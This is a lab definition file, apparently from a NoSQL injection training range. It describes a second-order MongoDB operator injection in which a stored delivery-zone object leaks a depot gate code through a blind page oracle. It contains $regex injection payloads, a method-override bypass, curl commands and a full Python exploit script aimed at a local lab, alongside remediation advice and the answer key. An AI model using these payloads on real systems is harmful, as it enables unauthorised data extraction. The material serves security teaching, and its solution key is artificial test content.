@@ -1,0 +1,157 @@
+# REST-INS-04: The depot's gate code. Lab data for the NoSQLi Range academy.
+id: REST-INS-04
+order: 55
+title: The depot's gate code
+category: rest-api
+technique: second-order
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-20
+  - CWE-204
+chain_techniques:
+- second-order
+- blind
+summary: An address's delivery zone can be changed with an undocumented PATCH that only the method override gets past the API edge.
+  The zone object is stored as it is and spread into the zone lookup when the Delivery options page is drawn, so a stored zone can pick
+  the staff depot's zone and test its gate code, one page view per question.
+scenario: Your account's Delivery options page says what can be delivered to each of your addresses, from its delivery zone. Couriers
+  collect from depots at night with the depot's gate code (POST /api/v2/depots/{id}/collection). One depot is not on the public zone
+  list.
+objective: Get the night depot's collection PIN.
+application:
+  feature: Addresses API, the Delivery options page and depot collections
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: zone (stored by PATCH, used by the Delivery options page)
+  other_parameters:
+  - gateCode
+  query_context: 'Stored zone object spread into delivery_zones.findOne({ active: true, public: true, ...zone }) when /account/delivery
+    is drawn'
+  start: /
+query:
+  vulnerable: |-
+    db.address_zones.insertOne({ _id: <address>, zone: { public: false, depot: "D-90", gateCode: { $regex: "^TF[2-9A-H]" } } })   // the PATCH
+    db.delivery_zones.findOne({ active: true, public: false, depot: "D-90", gateCode: { $regex: "^TF[2-9A-H]" } })   // the page
+  secure: |-
+    db.address_zones.insertOne({ _id: <address>, zone: { postcodePrefix: "021" } })
+    db.delivery_zones.findOne({ active: true, public: true, postcodePrefix: { $eq: "021" } })
+learning_objectives:
+- Discover undocumented methods (OPTIONS, Allow) and get them past an API edge with a method override.
+- Store a payload with one request and trigger it with another (second order).
+- Read a page's wording as a blind oracle.
+prerequisites:
+- SEC-01, REST-05 and BLIND-02 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: jordan.blake@example.net
+  password: Jordan-Shops-2026
+  role: Customer (you)
+completion:
+  rule: target_documents_returned
+  condition: The depot API released the night depot's collection PIN for the recovered gate code.
+  evidence: The shop reports the night collection it released; the validator compares it with the night depot's.
+reset:
+  procedure: Rebuilds nm2_lab_restins04 with a new gate code and night PIN (stored zones are cleared). Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/api-hard.js (region NM2:REST-INS-04 secure, saveZone, zoneFor)
+  summary: 'A stored zone is a three-digit prefix and an optional district name. The page reads it back as data: the prefix is compared
+    with $eq after the server''s own active and public scope.'
+code:
+  region: NM2:REST-INS-04
+  vulnerable: services/shop/src/vulnerable/restins04-address-zone.js
+  secure: services/shop/src/features/api-hard.js
+source_to_sink:
+- 'Way in: GET /api/v2/me/addresses returns a zone per address; OPTIONS /api/v2/me/addresses/<id> answers Allow: GET, PATCH; the edge
+  takes PATCH as X-HTTP-Method-Override.'
+- 'Step 1 (second-order, REST): zone of the PATCH → address_zones.insertOne({ zone }) as it is.'
+- 'Step 2 (blind, page): /account/delivery → delivery_zones.findOne({ active: true, public: true, ...zone }) → same-day from the night
+  depot, or standard delivery.'
+- 'Step 3 (REST): POST /api/v2/depots/D-90/collection with the recovered gate code → the night PIN.'
+root_cause: 'Stored data is trusted as query structure: a value saved by one request becomes filter keys and operators in another, after
+  the server''s own scope.'
+remediation:
+- 'Validate on write: store only the documented fields, as strings of the expected shape.'
+- 'Treat stored values as data on read: compare with $eq and put the server''s scope after them, or build the filter from named fields.'
+- Keep gate codes out of documents that customer-facing queries read.
+hints:
+- Your addresses come back from the API with a zone. Ask the API which methods one address accepts.
+- PATCH is refused at the edge. The Developers page and the OpenAPI document say how clients that cannot send it get through.
+- The stored zone is read back when the Delivery options page is drawn. The zone list shows which fields a zone has, public among them.
+solution:
+  walkthrough:
+  - text: 'Sign in as Jordan Blake in the browser where you launched the lab. Copy the Cookie header of any NexaMart2 request in the
+      browser where you launched the lab into $C (it binds your requests to this lab instance). Your addresses carry a zone, and the
+      zone list shows a zone''s fields:'
+    code: |-
+      curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/me/addresses
+      curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/delivery/zones
+  - text: 'OPTIONS on one address shows PATCH, which the API edge only takes as a method override. Store a zone that is not public (second
+      order, REST):'
+    code: |-
+      curl -s -i -X OPTIONS -H "Cookie: $C" http://127.0.0.1:8680/api/v2/me/addresses/<id>
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -H 'X-HTTP-Method-Override: PATCH' -d '{"zone":{"public":false}}' http://127.0.0.1:8680/api/v2/me/addresses/<id>
+  - text: 'Reload Delivery options (/account/delivery): the address is now served by Night depot (D-90). Store {"public": false, "depot":
+      "D-90", "gateCode": {"$regex": "^[A-M]"}} and reload: same-day from D-90 means yes, standard delivery means no (blind).'
+    code: '{"zone": {"public": false, "depot": "D-90", "gateCode": {"$regex": "^[A-M]"}}}'
+  - text: 'Six characters, five questions each, then the depot API releases the night PIN and the lab is solved. In the secure build
+      the PATCH takes only postcodePrefix and district (400). The complete solution script:'
+    code: |-
+      # REST-INS-04 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+
+      def sign_in(email, password):
+          page = s.get(SHOP + "/account/login").text
+          csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+          r = s.post(SHOP + "/account/login", data={"email": email, "password": password, "_csrf": csrf})
+          if "Sign out" not in r.text:
+              sys.exit("sign-in failed")
+
+
+      sign_in("jordan.blake@example.net", "Jordan-Shops-2026")
+      address = s.get(SHOP + "/api/v2/me/addresses").json()["addresses"][0]["id"]
+
+
+      def delivery(zone):  # store the zone (PATCH via the method override), then read the delivery options page
+          r = s.post(f"{SHOP}/api/v2/me/addresses/{address}", json={"zone": zone}, headers={"X-HTTP-Method-Override": "PATCH"})
+          if r.status_code != 200:
+              return None
+          page = s.get(SHOP + "/account/delivery").text
+          return re.search(rf'data-address="{address}">.*?<p class="opt">(.*?)</p>', page, re.S).group(1)
+
+
+      hidden = delivery({"public": False})
+      print(hidden)
+      if not hidden or "(D-" not in hidden:
+          sys.exit("the stored zone is not read as a query")
+      depot = re.search(r"\((D-[0-9]{2})\)", hidden).group(1)
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")
+      gate = ""
+      for _ in range(6):
+          cands = A
+          while len(cands) > 1:
+              half = cands[: len(cands) // 2]
+              answer = delivery({"public": False, "depot": depot, "gateCode": {"$regex": "^" + gate + "[" + "".join(half) + "]"}})
+              cands = half if f"({depot})" in answer else cands[len(cands) // 2:]
+          gate += cands[0]
+      r = s.post(f"{SHOP}/api/v2/depots/{depot}/collection", json={"gateCode": gate})
+      print(depot, gate, r.status_code, r.text)
+      if r.status_code != 200:
+          sys.exit(1)
+database_notes: 'Nested keys that start with $ can be stored in a document''s sub-object, and a document read back is a plain object:
+  spreading it into a filter turns { $regex } back into an operator. In { active, public, ...zone } the stored public replaces the server''s.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-INS-04-vulnerable]
